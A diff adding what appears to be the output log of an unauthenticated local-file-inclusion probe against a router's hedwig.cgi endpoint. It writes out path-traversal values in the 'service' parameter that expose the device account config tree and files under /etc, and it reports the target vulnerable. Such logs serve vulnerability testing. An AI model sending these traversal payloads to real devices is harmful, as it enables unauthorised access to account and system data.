@@ -1,0 +1,17 @@
+hedwig.cgi unauthenticated LFI probe
+target: from HEDWIG_TARGET (not printed)
+
+[+] baseline: module node created ('No implementation for' observed)
+
+[HIT] config tree dump (/device/account, /device/session)
+      service=../../webinc/getcfg/DEVICE.ACCOUNT.xml
+      config tree visible: True
+
+[HIT] traversal out of /htdocs into /etc
+      service=../../../../etc/events/SENDMAIL
+
+[MISS] control: non-existent file
+      service=../../../../etc/events/NOSUCHFILE
+
+[VULNERABLE] unauthenticated traversal and PHP inclusion confirmed
+exit code: 0
